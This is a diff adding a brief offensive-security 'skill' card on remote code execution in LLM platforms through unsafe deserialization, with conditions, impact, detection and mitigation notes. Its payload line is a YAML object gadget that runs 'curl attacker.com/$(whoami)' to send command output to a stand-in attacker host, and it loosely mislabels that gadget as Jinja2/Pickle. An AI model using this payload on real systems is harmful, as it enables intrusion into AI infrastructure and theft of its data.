@@ -1,0 +1,9 @@
+Skill: AI/LLM RCE via Unsafe Deserialization
+Category: AI/LLM Infrastructure
+Payloads:
+  - Manifest payload targeting Jinja2/Pickle: `{"type": "template", "data": "!!python/object/apply:os.system ['curl attacker.com/$(whoami)']"}`
+Conditions: LLM platforms (like LangSmith) using unsafe deserialization for manifests or dangerous template formats (Jinja2) in playgrounds.
+Impact: Remote Code Execution (RCE) on the underlying infrastructure, potential exfiltration of training data/model weights.
+Detection: Identify endpoints accepting manifests, templates, or model configurations. Test for classic deserialization gadgets in the context of the AI stack.
+Mitigation: Use safe deserialization methods (e.g., `yaml.safe_load`). Sandbox sandbox execution of templates.
+References: LangSmith Playground RCE (2025).
